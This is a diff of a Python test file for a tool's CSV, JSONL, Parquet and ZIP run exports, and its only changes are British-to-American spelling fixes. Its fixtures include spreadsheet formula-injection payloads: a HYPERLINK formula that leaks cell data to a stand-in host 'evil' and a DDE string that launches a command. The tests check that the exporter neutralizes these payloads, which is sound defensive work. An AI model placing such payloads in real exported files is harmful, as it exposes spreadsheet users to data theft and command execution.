@@ -1,4 +1,4 @@
-"""Exports: CSV/JSONL/Parquet/ZIP of runs (formula neutralising, odd values, deduped runs, streamed and
+"""Exports: CSV/JSONL/Parquet/ZIP of runs (formula neutralizing, odd values, deduped runs, streamed and
 buffered output) and download names."""
 
 from __future__ import annotations
@@ -20,7 +20,7 @@ from .conftest import Api
 OPENAI = {"base_url": "http://mock/v1", "model": "mock-1"}
 
 
-def test_csv_neutralises_spreadsheet_formulas():
+def test_csv_neutralizes_spreadsheet_formulas():
     rows = [
         {"output_text": '=HYPERLINK("http://evil/?"&A1,"x")', "n": -3, "s": "-0.5"},
         {"output_text": "@SUM(1+1)", "n": 2, "s": "+cmd|' /C calc'!A0"},
@@ -134,7 +134,7 @@ async def test_zip_exports_check_runs_first_and_carry_every_result(api: Api):
     assert json.loads(zf.read("data/manifest.json"))["runs"][0]["results"] == 12
 
 
-def test_csv_cells_neutralise_every_owasp_formula_start():
+def test_csv_cells_neutralize_every_owasp_formula_start():
     from vaelqairn.util import csv_cell
 
     for text in ("=1+1", "+A1", "@SUM(A1)", "\tx", "\rx", "\nx", "＝1+1", "＋1", "－1", "＠SUM(A1)"):
